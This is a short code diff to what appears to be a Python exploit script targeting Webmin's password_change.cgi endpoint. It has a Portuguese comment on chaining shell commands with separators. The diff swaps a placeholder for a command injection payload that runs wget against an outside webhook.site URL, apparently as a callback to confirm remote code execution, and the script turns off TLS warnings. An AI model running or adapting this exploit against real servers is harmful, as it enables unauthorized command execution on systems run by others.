@@ -6,7 +6,8 @@ requests.packages.urllib3.disable_warnings()
 
 def webmin_shell(url):
     # Comando a executar (encadeia com ; && | normalmente)
-    cmd = 'seu cmd aqui'
+
+    cmd = 'wget  https://webhook.site/e5ba363a-bda5-461d-ba24-514a86029a42/webmin'
 
     shell_url = f"{url}/password_change.cgi"
     headers = {
